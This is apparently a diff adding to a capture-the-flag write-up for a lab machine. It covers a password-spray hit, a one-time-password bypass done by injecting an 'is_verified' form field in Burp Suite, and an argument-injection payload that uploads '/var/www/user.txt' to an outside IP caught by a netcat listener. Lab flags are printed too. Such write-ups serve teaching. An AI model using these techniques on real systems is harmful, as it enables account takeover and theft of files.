@@ -77,7 +77,39 @@ MediaHub.. MediaHub2024 -> {"ok":false,"error":"Invalid credentials."}
 MediaHub.. MediaHub2025 -> {"ok":false,"error":"Invalid credentials."}
 MediaHub.. MediaHub2026 -> {"ok":true,"message":"Login success. OTP required.","redirect":"otp.php"}
 
-We have a hit our username is admin@mediahub.thm and the password is MediaHub2026!
+We have a hit our username is admin@mediahub.thm and the password is MediaHub2026
+Another wall is hit, as I try to login there is multifactor enabled requiring a pin 
+Let's boot up burpsuite and see if there are any fields I can change 
+
+When analyzing the behavior of the page we can see this json information 
+
+{"ok":false,"error":"Invalid OTP. Try again.","is_verified":false}
+
+In the form data we see this 
+
+geckoformboundary36ad7bb275b2f98d30037dbe22d9f907
+Content-Disposition: form-data; name="otp"
+000000
+------geckoformboundary36ad7bb275b2f98d30037dbe22d9f907--
+
+Let's change some of the info to match that of a proper login 
+
+Content-Disposition: form-data; name="is_verified"
+True
+
+Changing the form data let us to a succesfull login, with that change on Burp Suite I was able to enter the admin portal
+and retrieve the first flag 
+THM{ADMIN_ACCESS_USING_BURP} 
+First flag found!
+
+On this page we can search up a http link and will return a raw output
+We can use this behavior against the page 
+Payload: http://mediahub.com/ -F file=@/var/www/user.txt http://10.130.64.88:4444
+Now lets create a netcat listener on port 4444 
+nc -lvnp 4444
+Once the payload runs on the listener we are returned the flag directly 
+THM{SYSTEM_PWNED_SUCCESSFULLY}
+Final Flag Found!
 
 
 
